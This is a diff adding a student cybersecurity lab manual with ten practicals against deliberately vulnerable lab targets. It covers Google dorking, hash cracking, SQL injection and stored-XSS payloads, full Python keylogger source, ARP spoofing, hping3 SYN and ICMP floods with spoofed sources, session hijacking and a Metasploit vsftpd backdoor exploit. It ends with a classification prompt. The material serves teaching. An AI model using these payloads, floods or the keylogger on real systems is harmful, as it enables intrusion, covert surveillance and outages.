@@ -1,0 +1,630 @@
+PRACTICAL 1: GOOGLE AND WHOIS RECONNAISSANCE
+
+Software Needed
+•	A web browser (Chrome or Firefox)
+•	Internet connection
+
+Steps to Perform
+
+Part A: Google Reconnaissance / Google Dorking
+
+Step 1: Open your browser and go to www.google.com
+
+Step 2: Search for a website you want to investigate. In the practical, the example used is cricbuzz.com. Type cricbuzz.com in the search bar and press Enter. Look at what pages come up and note down what kind of website it is.
+
+Step 3: Perform Advanced Google Search (called Google Dorking). This is used to find internal pages of a website. Type these one by one in Google search and note your observations:
+site:youtube.com
+(This shows only pages from youtube.com)
+site:youtube.com login
+(This shows login pages of youtube)
+site:youtube.com admin
+(This tries to find admin pages)
+site:youtube.com news
+(This shows news-related pages)
+
+Step 4: Observe and note down the following information from your search results:
+•	Website Name: youtube
+•	Website Type: Content Creation of all types
+•	Important Pages Found: News page, Login Page, Sign-up Page, Careers Page
+•	Content Available: Live Scores, News, Match highlights
+•	Organization Info: Youtube is a popular content creation and content watching website
+
+📌 NOTE: Google Dorking helps you find pages that are indexed but not always shown on the homepage. You are not hacking — you are using Google's own search features.
+
+Part B: WHOIS Lookup using who.is
+
+Step 5: Open a new browser tab. Go to this website:
+https://who.is
+
+Step 6: In the search box on who.is, type the domain name you want to look up. For example, type youtube.com and press Enter.
+
+Step 7: Observe the domain information that appears. You will see details like:
+•	Registrar — who registered the domain
+•	Registration Date — when the domain was first registered
+•	Expiry Date — when the domain expires
+•	Name Servers — which servers handle the DNS for this domain
+•	Registrant Organization / Country — who owns it
+•	IP Address and Host information
+•	Diagnostic / DNS records section
+
+Step 8: Note down all the important information shown. You have now completed a basic WHOIS reconnaissance on the domain.
+
+
+PRACTICAL 2: ENCRYPTION AND DECRYPTION WITH CRYPTOOL AND CAIN & ABEL
+
+Software Needed
+•	CrypTool 1 (v1.4.42) — must be installed on Windows
+•	Cain & Abel — must be installed on Windows (disable antivirus first)
+
+Part A: Encryption and Decryption using CrypTool
+
+Step 1: Open your browser and search for "CrypTool 1.4.42 download". Download it from the official site https://www.cryptool.org/en/ct1/ and run the installer. Accept all defaults and finish the installation.
+
+Step 2: Open CrypTool 1 from your desktop or Start menu. When it opens, go to the menu at the top and click File → New. A new blank text document window will open inside CrypTool.
+
+Step 3: In the blank document area, type your plain text. For example, type:
+Hello this is my secret message
+
+Step 4: Now encrypt the text. Click on the menu Encrypt/Decrypt at the top. Go to Symmetric (Encrypt) and from the list choose RC4. A dialog box will appear asking for a key. Type any key you want, for example:
+mykey123
+Then click the Encrypt button. You will see a new window appear with the cipher text (unreadable encrypted text). Keep this cipher text window open.
+
+Step 5: Now decrypt the cipher text back to plain text. Make sure the cipher text window is active (click on it). Go to Encrypt/Decrypt → Symmetric (Decrypt) → RC4. Type the SAME key you used for encryption:
+mykey123
+Click Decrypt. You will see the original plain text appear. This confirms that encryption and decryption worked correctly with the same key.
+
+
+Part B: Encryption and Decryption using Cain & Abel (Password Hash Cracking)
+Step 1: Download Cain & Abel. Search "Cain and Abel password recovery" or download from: https://github.com/xchwarze/cain. Install it on Windows. During installation accept all prompts. WinPcap may also be installed — allow it.
+
+Step 2: Open Cain & Abel as Administrator (right-click the icon → Run as Administrator).
+
+Step 3: Click on the Cracker tab at the top.
+
+Step 4: In the left panel you will see various hash types (LM Hashes, NTLM Hashes, MD5, SHA1, etc.). Click on the type you want to work with, for example MD5 Hashes.
+
+Step 5: Right-click in the empty area on the right side and choose Add to List or Add Hash. Type in a hash value to crack. For example, add the MD5 hash of the word "password":
+5f4dcc3b5aa765d61d8327deb882cf99
+
+Step 6: Right-click the added hash entry and choose Dictionary Attack or Brute Force Attack to try to crack it. Cain & Abel will attempt to find the original word that produced this hash.
+
+Step 7: After the attack runs, if successful, you will see the cracked password shown next to the hash in the Password column.
+
+
+PRACTICAL 3: SQL INJECTION
+
+Software Needed
+•	XAMPP installed and running (Apache + MySQL)
+•	DVWA zip downloaded from https://github.com/digininja/DVWA
+•	Notepad (to edit config file)
+•	Web browser
+
+Steps to Perform
+
+Step 1: Open XAMPP Control Panel. Start both Apache and MySQL by clicking the Start buttons next to each of them. Both should show green "Running" status.
+If doesn’t start got to C:\xampp\mysql\bin\my.ini and change  Under [client]port:3306 to 3307 same for Under [mysqld]
+
+Step 2: Download DVWA. Open your browser and go to:
+https://github.com/digininja/DVWA
+Click the green "Code" button → Download ZIP. Save the ZIP file to your Downloads folder.
+
+Step 3: Extract the DVWA ZIP file. Go to your Downloads folder, right-click the DVWA ZIP → Extract All → Extract. You will get a folder called DVWA-master.
+
+Step 4: Copy the DVWA-master folder. Now open File Explorer and go to: C:\xampp\htdocs\. Paste the DVWA-master folder here.
+
+Step 5: Rename the folder from DVWA-master to dvwa (all lowercase). This is important — the URL must be /dvwa/ not /DVWA-master/.
+
+Step 6: Configure DVWA. Inside the dvwa folder, open the config folder. You will see a file called config.inc.php.dist. Rename this file to config.inc.php (remove the .dist at the end). Now right-click config.inc.php → Open with Notepad.
+
+Step 7: In Notepad, find and change these lines:
+$_DVWA[ 'db_database' ] = getenv('DB_DATABASE') ?: 'aditya39050';
+$_DVWA[ 'db_user' ] = getenv('DB_USER') ?: 'root';
+$_DVWA[ 'db_password' ] = getenv('DB_PASSWORD') ?: '';
+$_DVWA[ 'default_security_level' ] = getenv('DEFAULT_SECURITY_LEVEL') ?: 'low';
+Make sure db_password is empty (as shown). Change impossible to low if you see that. Save and close Notepad.
+
+Step 8: Create the database. Open your browser and go to:
+http://localhost/phpmyadmin/
+Click "New" on the left side. Type the database name: aditya39050 and click Create.
+
+Step 9: In XAMPP, Stop both Apache and MySQL, then Start them again (this refreshes the configuration).
+
+Step 10: Open browser and go to:
+http://localhost/dvwa/setup.php
+Scroll to the bottom and click the button "Create / Reset Database". If everything is configured correctly, you will see success messages and be redirected to the login page.
+
+Step 11: Log in to DVWA. On the login page, enter:
+Username: admin
+Password: password
+Click Login. You should now see the DVWA dashboard.
+
+Step 12: Click on "SQL Injection" in the left menu. You will see a text box labeled "User ID".
+
+Step 13: Test 1 — Normal Input: Type 1 in the User ID box and click Submit. You will see one user's name and surname displayed. This is normal behavior.
+
+Step 14: Test 2 — Basic SQL Injection: Type the following in the User ID box and click Submit:
+1' OR '1'='1
+This will show ALL users in the database because the condition is always true. This is a basic SQL injection.
+
+Step 15: Test 3 — Another injection: Type:
+1 = 1
+And test:
+1*
+Observe the output for each.
+
+Step 16: Advanced — Create a new custom database. Go back to phpMyAdmin (http://localhost/phpmyadmin). Create a new database named tycs. Inside it, create a table named students with columns: id (INT, Auto Increment, Primary Key), name (VARCHAR 50), email (VARCHAR 100). Insert 2-3 rows of sample data.
+
+Step 17: Now go back to DVWA SQL Injection and test the same payloads. Observe how they return data from your custom database as well.
+
+
+PRACTICAL 4: PERSISTENT XSS (CROSS SITE SCRIPTING)
+
+Software Needed
+•	XAMPP installed and running (Apache + MySQL)
+•	DVWA set up in htdocs/dvwa/ (same setup as SQL Injection practical — use it directly if already done)
+•	Web browser
+
+Steps to Perform
+
+📌 NOTE: If you already set up DVWA in the SQL Injection practical, you can skip Steps 1–6 and go directly to Step 7.
+
+Step 1: Open XAMPP. Start Apache and MySQL.
+
+Step 2: Make sure DVWA is already inside C:\xampp\htdocs\dvwa\. If not, follow the DVWA setup steps from the SQL Injection practical first.
+
+Step 3: Open browser → go to:
+http://localhost/dvwa/
+Check the config file to make sure it shows db_user = root, db_password empty, and default_security_level = low.
+
+Step 4: Go to:
+http://localhost/dvwa/setup.php
+Click Create / Reset Database.
+
+Step 5: Go to http://localhost/phpmyadmin/ and make sure the DVWA database has been created (you should see tables like users, guestbook, etc.).
+
+Step 6: Log in to DVWA at:
+http://localhost/dvwa/login.php
+Username: admin    Password: password
+
+Step 7: In DVWA, go to DVWA Security (in the left menu). Set Security Level to Low. Click Submit.
+
+Step 8: Now click on "XSS (Stored)" in the left menu. You will see a page with two boxes: Name and Message.
+
+Step 9: Normal Test first. Type:
+Name: Aditya
+Message: Hello TYCS
+Click Sign Guestbook. You will see the message appear in the guestbook below. This is normal behavior — messages are stored in the database and shown to every visitor.
+
+Step 10: XSS Attack — Inject a script. Now type:
+Name: Aditya
+Message: <script>alert('XSS by aditya')</script>
+Click Sign Guestbook. A popup alert box will appear saying "XSS by aditya". This means the script was stored in the database and executed in the browser — this is Persistent (Stored) XSS.
+
+📌 NOTE: Every time ANY user visits this guestbook page, the script will run in THEIR browser automatically. This is why it is called Persistent XSS — it persists in the database.
+
+Step 11: Cookie Stealing Attack. Now type:
+Name: Aditya
+Message: <script>alert(document.cookie)</script>
+Click Sign Guestbook. An alert box will pop up showing the current session cookie value (e.g., security=low; PHPSESSID=...). This demonstrates that an attacker can steal session cookies using XSS.
+
+
+PRACTICAL 5: KEY LOGGER IN PYTHON
+
+Software Needed
+•	Python 3 installed (with "Add Python to PATH" checked during installation)
+•	pynput library — installed via pip
+•	Any text editor (Notepad, VS Code, or IDLE)
+
+Steps to Perform
+
+Step 1: Verify Python is installed. Open Command Prompt (search cmd → open). Type:
+python --version
+You should see something like Python 3.x.x. If you see an error, re-install Python from python.org and make sure to check "Add Python to PATH".
+
+Step 2: Install the pynput library. In the same Command Prompt, type:
+pip install pynput
+Wait for it to download and install. You should see "Successfully installed pynput-...". If pip is not found, try:
+python -m pip install pynput
+
+Step 3: Create the keylogger Python file. Open Notepad (or any text editor). Copy the following code exactly:
+
+from pynput.keyboard import Key, Listener
+import logging
+
+log_dir = ""
+
+logging.basicConfig(
+    filename=(log_dir + "key_log.txt"),
+    level=logging.DEBUG,
+    format='%(asctime)s:%(message)s:'
+)
+
+def on_press(key):
+    logging.info(str(key))
+
+with Listener(on_press=on_press) as listener:
+    listener.join()
+
+Step 4: Save the file. In Notepad, click File → Save As. Navigate to your Desktop. In the "File name" box type: keylogger.py. In the "Save as type" box choose All Files. Click Save. You should now see keylogger.py on your Desktop.
+
+Step 5: Run the keylogger. Go back to Command Prompt. Type the following to navigate to the Desktop:
+cd Desktop
+Then run the keylogger:
+python keylogger.py
+The program will start running silently (no output on screen — that is normal).
+
+Step 6: Test the keylogger. While keylogger.py is running, open Notepad or any application and type some words, for example: Hello World 123. Go back to Command Prompt and press Ctrl + C to stop the keylogger.
+
+Step 7: Check the log file. Go to your Desktop. You will see a new file called key_log.txt has been created. Open it. Inside you will see all the keys you pressed, recorded with timestamps. For example:
+2025-01-01 10:00:01:Key.shift:
+2025-01-01 10:00:01:'h':
+2025-01-01 10:00:01:'e':
+
+PRACTICAL 6: LINUX NETWORK ANALYSIS AND ARP POISONING
+
+Software Needed
+•	VirtualBox installed on your Windows PC
+•	A Linux VM already set up in VirtualBox (Ubuntu or Kali) — referred to as "the VM"
+•	Internet connection (for Part A) or two VMs on same network (for Part B)
+
+Part A: Linux Network Analysis
+
+📌 NOTE: All commands below are typed inside the Linux Virtual Machine terminal, not on your Windows PC.
+
+Step 1: Open VirtualBox. Start your Linux VM. Wait for it to boot and log in. Open the Terminal (press Ctrl + Alt + T or search for Terminal in apps).
+
+Step 2: Update the system. Type and press Enter:
+sudo apt upgrade
+Enter your password when asked. Wait for updates to finish. Press Y and Enter if asked to confirm.
+
+Step 3: Install net-tools (required for ifconfig and other network commands):
+sudo apt install net-tools -y
+
+Step 4: Show IP address of your VM:
+ip addr show
+You will see network interfaces (lo = loopback, enp0s3 or eth0 = your main interface). Note the IP address shown after "inet" — it will look like 10.0.2.15/24.
+
+Step 5: Show routing table (shows default gateway):
+ip route
+Look for the line starting with "default via" — that IP is your gateway (usually 10.0.2.2 in VirtualBox NAT).
+
+Step 6: Show full network info (ifconfig):
+ifconfig
+This shows IP address, MAC address, and packet statistics for all interfaces.
+
+Step 7: Test internet connectivity with ping:
+ping 8.8.8.8
+This pings Google's DNS server. You should see replies. Press Ctrl + C to stop.
+
+Step 8: Ping a domain name:
+ping google.com
+This pings google.com. If it works, DNS resolution is also working. Press Ctrl + C to stop.
+
+Step 9: Ping the default gateway:
+ping 10.0.2.2
+(Use the gateway IP shown in Step 5 — replace 10.0.2.2 if yours is different.) Press Ctrl + C to stop.
+
+Step 10: View all active connections and listening ports with numeric addresses:
+netstat -an
+This shows all active sockets.
+
+Step 11: View all connections with hostnames:
+netstat -a
+
+Step 12: View only numerical IPs (faster, no DNS lookup):
+netstat -n
+
+Step 13: View TCP connections only:
+netstat -t
+
+Part B: ARP Poisoning Attack
+Step 1: Open the Attacker VM terminal. Check your IP address and interface name:
+ifconfig
+Note: Your IP (example: 10.0.2.15), Interface name (example: enp0s3).
+
+Step 2: Check the routing table to find the gateway IP:
+ip route
+Note the gateway (example: 10.0.2.2).
+
+Step 3: Install dsniff package (which includes the arpspoof tool):
+sudo apt install dsniff -y
+
+Step 4: Install nmap (for scanning the network):
+sudo apt install nmap -y
+
+Step 5: Enable IP forwarding. This makes your attacker machine forward packets between victim and gateway (man-in-the-middle). Type:
+echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward
+You should see "1" printed — this means IP forwarding is now ON.
+
+Step 6: Scan the local network to find all devices (hosts). Replace the subnet with your own (based on your IP from Step 1):
+nmap -sn 10.0.2.0/24
+This will show all active hosts on the network. Note down the IPs:
+•	Attacker IP: 10.0.2.15 (your machine)
+•	Gateway IP: 10.0.2.2
+•	Target Machine IP: 10.0.2.3 (another VM or device)
+•	Interface: enp0s3
+
+Step 7: Check the arpspoof command help to understand it:
+arpspoof
+You will see the usage instructions.
+
+Step 8: Start ARP Spoofing — Tell the TARGET that YOU (attacker) are the GATEWAY. Open Terminal 1 and type:
+sudo arpspoof -i enp0s3 -t 10.0.2.3 10.0.2.2
+(Replace enp0s3 with your interface, 10.0.2.3 with target IP, 10.0.2.2 with gateway IP.) Leave this running.
+
+Step 9: Open a NEW Terminal window (Terminal 2). Start ARP Spoofing in the other direction — Tell the GATEWAY that YOU are the TARGET:
+sudo arpspoof -i enp0s3 -t 10.0.2.2 10.0.2.3
+Leave this running too. Now you are the man-in-the-middle — all traffic between target and gateway flows through your machine.
+
+Step 10: Press Ctrl + C in both terminals to stop the ARP spoofing when done.
+
+PRACTICAL 7: PORT SCANNING WITH NMAP
+
+Software Needed
+•	Nmap for Windows — downloaded and installed from https://nmap.org/download.html
+•	Npcap — downloaded and installed from https://npcap.com/ (install AFTER Nmap)
+•	Command Prompt (run as Administrator)
+
+Steps to Perform
+
+Step 1: Install Nmap. Open your browser and go to https://nmap.org/download.html. Download the latest stable Windows installer (it will be named something like nmap-7.xx-setup.exe). Run the installer and click Next through all the steps. When it asks to also install Npcap, allow it. Finish the installation.
+
+Step 2: Install Npcap separately if needed. Go to https://npcap.com/ and download the latest Npcap installer. Run it and click through the defaults. Npcap is required for Nmap to perform advanced scans on Windows.
+
+Step 3: Verify Nmap installation. Open Command Prompt as Administrator (search cmd → right-click → Run as Administrator). Type:
+nmap
+You should see a list of Nmap options and usage. If it says "nmap is not recognized", Nmap is not in your system PATH — reinstall it.
+
+Step 4: Perform ACK Scan. This scan sends ACK packets to determine if a firewall is present. Type:
+nmap -sA -T4 scanme.nmap.org
+scanme.nmap.org is a legal test target provided by Nmap. -T4 means speed level 4 (faster). Observe which ports are shown as "unfiltered" vs "filtered".
+
+Step 5: Perform SYN Scan (Half-Open Scan). This sends SYN packets but never completes the connection — faster and more stealthy. Type:
+nmap -sS -p22,113,139 scanme.nmap.org
+-p22,113,139 scans only those specific port numbers. Observe the state: open, closed, or filtered.
+
+Step 6: Perform FIN Scan. Sends FIN packets — used to bypass some firewalls. Type:
+nmap -sF -T4 scanme.nmap.org
+Observe the results. Open ports will not respond to FIN, while closed ports will respond with RST.
+
+Step 7: Perform NULL Scan. Sends packets with no flags set. Type:
+nmap -sN -p22 scanme.nmap.org
+This specifically checks port 22 (SSH). If open, the port will not respond. If closed, it will send RST.
+
+Step 8: Perform XMAS Scan. Sends packets with FIN, PSH, and URG flags set (looks like a lit-up Christmas tree). Type:
+nmap -sX -T4 scanme.nmap.org
+Observe which ports respond and what their state is.
+
+PRACTICAL 8: WIRESHARK SNIFFER
+
+Software Needed
+•	Wireshark — downloaded and installed from https://www.wireshark.org/download.html
+•	Npcap — installed (usually installs automatically with Wireshark on Windows)
+•	WiFi or Ethernet connection
+•	Web browser
+
+Steps to Perform
+
+Step 1: Install Wireshark. Go to https://www.wireshark.org/download.html. Download the Windows installer for your OS version (64-bit). Run the installer. During installation, it will ask to install Npcap — allow it. Finish installation.
+
+Step 2: Open Wireshark as Administrator. Search for Wireshark in Start Menu → right-click → Run as Administrator. This is required to capture packets.
+
+Step 3: Select your network interface. On the Wireshark welcome screen, you will see a list of network interfaces. Click on the one that is active — if you are on WiFi, click "Wi-Fi" or your wireless adapter name. You will immediately see network traffic scrolling (gray bars show activity). Double-click on it to start capturing.
+
+Step 4: Filter for TCP packets only. In the filter bar at the top, type:
+tcp
+Press Enter. Now you will only see TCP packets. Observe the Source IP, Destination IP, Protocol, and Info columns.
+
+Step 5: Filter for UDP packets. Clear the filter and type:
+udp
+Press Enter. Observe UDP packets (typically DNS, DHCP, streaming traffic).
+
+Step 6: Find the IP address of Wikipedia. Open a new Command Prompt and type:
+ping wikipedia.org
+Note the IP address shown in the ping response (example: 103.102.166.224). Now go back to Wireshark filter and type:
+ip.addr == 103.102.166.224
+(Replace with the actual IP you found.) You will see packets going to/from Wikipedia.
+
+Step 7: Capture login credentials from an HTTP website. Open your browser. Go to this deliberately vulnerable test website:
+http://testphp.vulnweb.com/signup.php
+This is a safe, intentionally vulnerable website for testing. First create an account — fill in a username and password and sign up. Then go to the login page and log in with those credentials.
+
+Step 8: In Wireshark, go to the filter bar and type:
+http
+Press Enter. Look for a packet that says POST in the Info column. Click on it. In the bottom panel, expand "HTML Form URL Encoded" or "Line-based text data". You will see the username and password you typed in plaintext.
+
+Step 9: Stop the capture by clicking the red square Stop button at the top of Wireshark.
+
+PRACTICAL 9: SESSION IMPERSONATION IN MOZILLA — AND DOS ATTACKS USING HPING
+
+Software Needed
+•	XAMPP installed and running (Apache + MySQL)
+•	DVWA set up in C:\xampp\htdocs\dvwa\
+•	Mozilla Firefox browser
+•	For Part B (DOS): VirtualBox with Kali Linux VM and Metasploitable 2 VM
+
+Part A: Session Impersonation in Mozilla Firefox
+
+Step 1: Open XAMPP Control Panel. Start Apache and MySQL.
+
+Step 2: Open Firefox browser. Go to:
+http://localhost/phpmyadmin/
+Make sure the DVWA database exists. If it does not, click New in phpMyAdmin, type dvwa and click Create.
+
+Step 3: Go to:
+http://localhost/dvwa/setup.php
+Click the button "Create / Reset Database". Wait for the success message.
+
+Step 4: Go to the DVWA login page:
+http://localhost/dvwa/login.php
+Log in with:
+Username: admin
+Password: password
+
+Step 5: After logging in, open Firefox Developer Tools. Press the F12 key. Click on the "Storage" tab at the top of Developer Tools. In the left panel click "Cookies" → click on "http://localhost". You will see a cookie named PHPSESSID with a long value. Copy that value carefully. For example:
+jsccbt67vt49758mplbrik5bg9
+Write it down or copy it somewhere.
+
+Step 6: Log out of DVWA. Go to:
+http://localhost/dvwa/logout.php
+You are now logged out and the session should be invalid.
+
+Step 7: Now impersonate the session. Press F12 again to open Developer Tools → Storage → Cookies → http://localhost. You will see the current PHPSESSID has changed (or there may be no session). Double-click on the PHPSESSID value and replace it with the old session ID you copied in Step 5:
+jsccbt67vt49758mplbrik5bg9
+Press Enter to save the new value.
+
+Step 8: Without entering any username or password, go to:
+http://localhost/dvwa/login.php
+Press Enter. If session impersonation is successful, you will be redirected directly into DVWA as admin — without typing any credentials. This is because the server still recognizes the old session cookie as valid.
+
+Part B: DOS Attacks Using hping3 (Kali Linux + Metasploitable 2)
+Step 1: Start Metasploitable 2 VM. Log in with username: msfadmin, password: msfadmin. Open the terminal and type:
+ifconfig
+Note the IP address. Example: 192.168.0.114
+
+Step 2: Start Kali Linux VM. Open the terminal. Type:
+ip a
+Note the Kali IP. Example: 192.168.0.115
+
+Step 3: On Metasploitable (victim), check current system load. Open terminal and type:
+top
+Observe the CPU usage. Keep this window open so you can watch it change during the attack.
+
+Step 4: On Kali, verify connectivity to Metasploitable. Type:
+ping 192.168.0.114
+You should get replies. Press Ctrl + C to stop. (Replace 192.168.0.114 with your actual Metasploitable IP.)
+
+Step 5: SYN Flood DOS (TCP). On Kali terminal, perform a SYN scan first to see open ports:
+nmap -sS -Pn 192.168.0.114
+Note port 80 is open (Apache web server). Now launch the SYN flood:
+sudo hping3 -S -p 80 --flood --rand-source 192.168.0.114
+-S = SYN flag, -p 80 = target port 80, --flood = send as fast as possible, --rand-source = use random source IPs (spoofed).
+
+Step 6: On Metasploitable, check SYN connections piling up. Open a new terminal on Metasploitable and type:
+netstat -ant | grep -i SYN_RECV
+You will see many connections in SYN_RECV state — these are half-open connections created by the flood. This is what overwhelms a server.
+
+Step 7: On Kali, press Ctrl + C to stop the flooding. On Metasploitable, check that the SYN_RECV connections are now clearing.
+
+Step 8: ICMP Flood DOS. On Metasploitable, first check ICMP stats:
+netstat -s | grep -i icmp
+Note the incoming ICMP count.
+
+Step 9: On Kali, send 4 normal ICMP pings first:
+ping -c 4 192.168.0.114
+Go back to Metasploitable and run the ICMP stat command again to see the count increased.
+
+Step 10: On Kali, launch ICMP flood:
+sudo hping3 --icmp --flood --rand-source 192.168.0.114
+Leave it running for 10-15 seconds.
+
+Step 11: On Metasploitable, in another terminal, watch ICMP packets arriving in real time:
+sudo tcpdump icmp
+You will see a massive flood of ICMP packets from random source IPs.
+
+Step 12: On Kali, press Ctrl + C to stop the ICMP flood. On Metasploitable, run the ICMP stats again:
+netstat -s | grep -i icmp
+The incoming ICMP count will have increased dramatically, confirming the flood was received.
+
+PRACTICAL 10: EXPLOITING WITH METASPLOIT (KALI LINUX)
+
+Software Needed
+•	VirtualBox installed on Windows
+•	Kali Linux VM installed in VirtualBox
+•	Metasploitable 2 VM downloaded from: https://sourceforge.net/projects/metasploitable/
+•	Both VMs set to Host-Only network adapter
+
+Steps to Perform
+
+Step 1: Download Metasploitable 2. Open your browser. Go to:
+https://sourceforge.net/projects/metasploitable/
+Click the green Download button. This will download a large ZIP file (about 800MB). Wait for the download to complete.
+
+Step 2: Extract the Metasploitable 2 ZIP file. Right-click the downloaded ZIP → Extract All → choose a folder (e.g., C:\VMs\Metasploitable2). After extraction, you will see a folder containing a file named Metasploitable.vmdk.
+
+Step 3: Open VirtualBox. Click the New button to create a new virtual machine. Configure it as follows:
+•	Name: Metasploitable2
+•	Type: Linux
+•	Version: Ubuntu (32-bit)
+•	Memory: 512 MB is enough
+•	On the Hard disk screen, choose "Use an existing virtual hard disk file"
+•	Click the folder icon and browse to the Metasploitable.vmdk file you extracted
+•	Click Create
+
+Step 4: Configure the network adapter for BOTH VMs (Kali and Metasploitable2). For each VM: In VirtualBox, click on the VM → Settings → Network → Adapter 1. Change "Attached to" from NAT to Host-only Adapter. Click OK. This puts both VMs on the same private network so they can talk to each other.
+
+Step 5: Start Metasploitable 2. Double-click it in VirtualBox. Log in with:
+Username: msfadmin
+Password: msfadmin
+Once logged in, type:
+ifconfig
+Note the IP address shown (example: 192.168.56.104). Write this down — this is the target IP.
+
+Step 6: Open Kali Linux VM. Start it and log in. Open a terminal. Type:
+ip a
+Note the Kali IP address (example: 192.168.56.106). This is the attacker IP.
+
+Step 7: Verify connectivity between VMs. On Kali terminal, ping the Metasploitable IP:
+ping 192.168.56.104
+(Replace with your actual Metasploitable IP.) You should get replies. Press Ctrl + C.
+
+Step 8: Scan Metasploitable 2 for open services. On Kali, run a version scan:
+nmap -sV 192.168.56.104
+This shows all open ports AND the software versions running. You will see many vulnerable services like FTP (vsftpd 2.3.4), SSH, Telnet, HTTP (Apache), MySQL, Samba, etc. Note all of them down. This information helps choose which exploit to use.
+
+Step 9: Launch Metasploit Framework. On Kali terminal, type:
+msfconsole
+Wait for it to load. The Metasploit prompt will appear as: msf6 > (or msf5 > depending on version). This may take 1-2 minutes.
+
+Step 10: Search for the vsftpd exploit. Nmap showed vsftpd 2.3.4 is running — this has a famous backdoor. At the msf6 > prompt, type:
+search vsftpd
+You will see a result: exploit/unix/ftp/vsftpd_234_backdoor. Note the number shown on the left (e.g., 0).
+
+Step 11: Select the exploit:
+use exploit/unix/ftp/vsftpd_234_backdoor
+
+Step 12: View the options for this exploit:
+show options
+You will see RHOSTS (remote host / target IP) needs to be set.
+
+Step 13: Set the target IP (RHOSTS):
+set RHOSTS 192.168.56.104
+(Replace with your Metasploitable IP.)
+
+Step 14: Run the exploit:
+run
+Wait 10-30 seconds. If successful, you will see a message like "Command shell session X opened". You now have a shell (command line) inside the Metasploitable machine.
+
+Step 15: Verify access. Type these commands inside the opened shell:
+whoami
+This should return: root (meaning you have full admin access)
+id
+Shows: uid=0(root) gid=0(root) — root access confirmed
+hostname
+Shows the hostname of the Metasploitable machine (metasploitable).
+
+
+Below are 10 Cyber Security practicals with short descriptions:
+
+Practical 1 - Google and Whois Reconnaissance: Perform information gathering using Google dorking techniques and Whois lookup to identify domain ownership, IP details, and publicly available data.
+
+Practical 2 - Encryption and Decryption with CrypTool and Cain & Abel: Use CrypTool for cryptographic operations and Cain & Abel to demonstrate password cracking and decryption techniques.
+
+Practical 3 - SQL Injection: Demonstrate SQL Injection attacks on a vulnerable web application to bypass authentication and extract database information.
+
+Practical 4 - Persistent XSS Cross Site Scripting: Perform stored (persistent) XSS attack by injecting malicious scripts into a web application and observing execution on multiple users.
+
+Practical 5 - Key Logger in Python: Develop a basic keylogger using Python to capture and store keystrokes for monitoring purposes.
+
+Practical 6 - Linux Network Analysis and ARP Poisoning: Use Linux tools to analyze network traffic and perform ARP poisoning to intercept communication between devices.
+
+Practical 7 - Port Scanning with Nmap: Use Nmap to scan target systems, identify open ports, services, and potential vulnerabilities.
+
+Practical 8 - Wireshark Sniffer: Capture and analyze network packets using Wireshark to understand protocols and traffic flow.
+
+Practical 9 - Session Impersonation in Mozilla and DOS Attacks using hping: Demonstrate session hijacking in Mozilla Firefox and perform Denial of Service attacks using hping tool.
+
+Practical 10 - Exploiting with Metasploit (Kali Linux): Use Metasploit Framework in Kali Linux to identify, exploit vulnerabilities, and gain access to target systems.
+
+I will give you a question below. Just tell me:
+"Your question belongs to Practical [number]".
